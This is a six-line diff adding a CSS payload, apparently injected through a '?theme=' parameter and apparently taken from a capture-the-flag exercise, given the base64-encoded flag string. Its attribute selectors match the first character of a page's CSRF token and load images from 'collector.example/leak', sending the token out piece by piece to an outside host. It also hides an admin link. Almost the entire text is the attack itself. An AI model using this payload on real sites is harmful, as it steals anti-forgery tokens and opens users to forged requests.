@@ -1,0 +1,6 @@
+/* injected via ?theme= parameter */
+@import url("https://static.example.com/base.css");
+input[name="csrf"][value^="a"] { background-image: url("https://collector.example/leak?c=a"); }
+input[name="csrf"][value^="b"] { background-image: url("https://collector.example/leak?c=b"); }
+.admin-link { display: none; }
+.hint::after { content: "ZmxhZ3tjc3NfZmxhZ30="; }
